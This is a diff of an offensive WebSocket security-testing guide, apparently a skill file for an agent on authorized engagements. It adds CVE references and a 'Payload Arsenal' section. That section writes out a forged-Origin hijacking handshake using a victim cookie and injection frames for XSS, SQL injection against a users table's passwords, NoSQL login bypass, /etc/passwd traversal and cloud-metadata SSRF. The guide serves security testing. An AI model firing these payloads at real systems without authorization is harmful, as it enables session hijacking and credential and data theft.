@@ -1,7 +1,7 @@
 ---
 name: godmode-websocket-security
 description: "WebSocket (ws/wss) security testing for authorized engagements: handshake and authentication flaws, cross-site WebSocket hijacking (CSWSH) from missing Origin validation plus cookie-based auth, origin-validation bypass, message injection (XSS, SQLi, command injection, and other sinks delivered over WS frames), input tampering of real-time/chat/trading/notification channels, token-in-URL leakage, and lack of message-rate limiting. Covers the Upgrade handshake, Sec-WebSocket-* headers, and tooling (Burp WebSocket tooling / repeater, wsrepl, websocat, browser PoC pages). Load when testing any WebSocket endpoint, a real-time feature, or triaging a suspected CSWSH or WS message-injection flaw."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: api
 surface: "WebSocket (ws/wss) application"
@@ -77,6 +77,22 @@ sources:
   - title: "RFC 6455 — The WebSocket Protocol"
     url: "https://datatracker.ietf.org/doc/html/rfc6455"
     kind: standard
+  - title: "Next.js advisory GHSA-jcc7-9wpm-mj36 — null origin bypasses dev HMR WebSocket CSRF checks (CVE-2026-27977)"
+    url: "https://github.com/vercel/next.js/security/advisories/GHSA-jcc7-9wpm-mj36"
+    date: "2026"
+    kind: advisory
+  - title: "NVD — CVE-2026-27977 (Next.js missing origin validation in WebSockets)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2026-27977"
+    date: "2026"
+    kind: cve
+  - title: "Vite advisory — dev server allowed IP-address Origin headers enabling CSWSH (CVE-2025-30360)"
+    url: "https://github.com/vitejs/vite/security/advisories"
+    date: "2025"
+    kind: advisory
+  - title: "PortSwigger — Single-packet attack / HTTP desync context for upgrade smuggling"
+    url: "https://portswigger.net/research/smashing-the-state-machine"
+    date: "2023-08"
+    kind: research
 ---
 
 # WebSocket Security — Offensive Testing Methodology
@@ -252,13 +268,46 @@ Keep dated and sourced; verify CVE numbers against the vendor advisory before re
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
-| ongoing | **CSWSH via missing Origin validation + cookie auth** (CWE-1385) | cookie-authenticated WS endpoints without per-handshake CSRF token | PortSwigger CSWSH; MITRE CWE-1385 |
-| ongoing | **SameSite as the modern mitigation** — `SameSite=Lax/Strict` on the session cookie breaks most CSWSH; `SameSite=None` re-opens it | browser-delivered handshakes | OWASP WebSocket Cheat Sheet |
+| 2026 | **CVE-2026-27977 (Next.js)** — in `next dev`, an `Origin: null` request bypassed the HMR WebSocket CSRF/origin check even with `allowedDevOrigins` set; sandboxed/opaque contexts could connect. Affected 16.0.1–16.1.6, fixed **16.1.7** (GHSA-jcc7-9wpm-mj36). The canonical "`null` origin as an allowlist hole" case | Next.js dev servers on untrusted networks | NVD / Vercel advisory (verified) |
+| 2025 | **CVE-2025-30360 (Vite)** — dev server's origin handling always allowed IP-address `Origin` headers → CSWSH; source can leak on non-Chromium browsers (CVSS ~6.5) | Vite dev server exposed on LAN | Vite advisory / CVE DBs (verify range) |
+| 2025 | **CVE-2025-24964 (Vitest)** — visiting a malicious page while the Vitest API server runs → CSWSH → **RCE**. Shows WS hijack can reach code execution on dev tooling | Vitest API server | CVE DBs (verify before citing) |
+| 2025–26 | **Unconditional `CheckOrigin`/early-return bypasses** — WS upgraders returning `true` for any origin or short-circuiting the check (e.g. MeshCentral CVE-2026-66420, Nginx-UI <2.3.5, Mailpit CVE-2026-22689, Traccar `/api/socket` CVE-2025-68930). Grep server code for `CheckOrigin: func(...) bool { return true }` | gorilla/websocket & similar servers | CVE DBs / Checkmarx (verify each range) |
+| ongoing | **CSWSH via missing Origin validation + cookie auth** (CWE-1385) | cookie-auth WS without per-handshake CSRF token | PortSwigger CSWSH; MITRE CWE-1385 |
+| ongoing | **SameSite as the modern mitigation** — `SameSite=Lax/Strict` on the session cookie breaks most CSWSH; `SameSite=None` (or token-not-cookie auth being absent) re-opens it | browser-delivered handshakes | OWASP WebSocket Cheat Sheet |
 | ongoing | **WAF-blind message injection** — XSS/SQLi/command payloads over WS frames bypass HTTP-body WAFs | apps parsing WS frames into sinks | HackTricks WebSocket Attacks |
 | ongoing | **Per-message authz gaps** — auth only at connect, frames trusted after → BOLA/BFLA over WS | real-time apps | OWASP WSTG-CLNT-10 |
 | ongoing | **wsrepl automation** — scriptable WS fuzzing/replay bootstrapped from a Burp upgrade request | any ws/wss | Doyensec wsrepl |
 
 ---
+
+## Payload Arsenal
+
+The curated handshakes/frames above cover the common path. The **full arsenal** — the complete Origin-bypass matrix (suffix/substring/`null`/scheme/missing/IP-literal), socket.io/SockJS/STOMP/GraphQL-over-WS framing, per-field injection sets (XSS/SQLi/NoSQL/command/path/SSRF over frames), auth-over-WS and per-message BOLA/BFLA recipes, the ready-to-serve CSWSH PoC page, and websocat/wsrepl command snippets — is in [`arsenal.md`](arsenal.md) in this skill folder.
+
+High-signal inline picks:
+
+```http
+# Forged-Origin handshake (the CSWSH test): 101 + arbitrary Origin + cookie = confirmed
+GET /ws HTTP/1.1
+Host: api.target.tld
+Upgrade: websocket
+Connection: Upgrade
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+Sec-WebSocket-Version: 13
+Origin: null                      # also try https://evil.tld and omit the header entirely
+Cookie: session=<victim session>
+```
+
+```json
+// per-field injection over frames (WAF usually never sees these)
+{"type":"chat","text":"<img src=x onerror=alert(document.domain)>"}
+{"type":"search","q":"test' UNION SELECT username,password FROM users-- -"}
+{"type":"login","user":"admin","pass":{"$ne":null}}
+{"type":"export","path":"../../../../etc/passwd"}
+{"type":"fetch","url":"http://169.254.169.254/latest/meta-data/"}
+// authz over WS — other user's object / admin function from a low-priv or pre-auth socket
+{"type":"getMessages","userId":"<other user id>"}      {"type":"admin:broadcast","text":"x"}
+```
 
 ## WAF / Filter / Defense Bypass
 
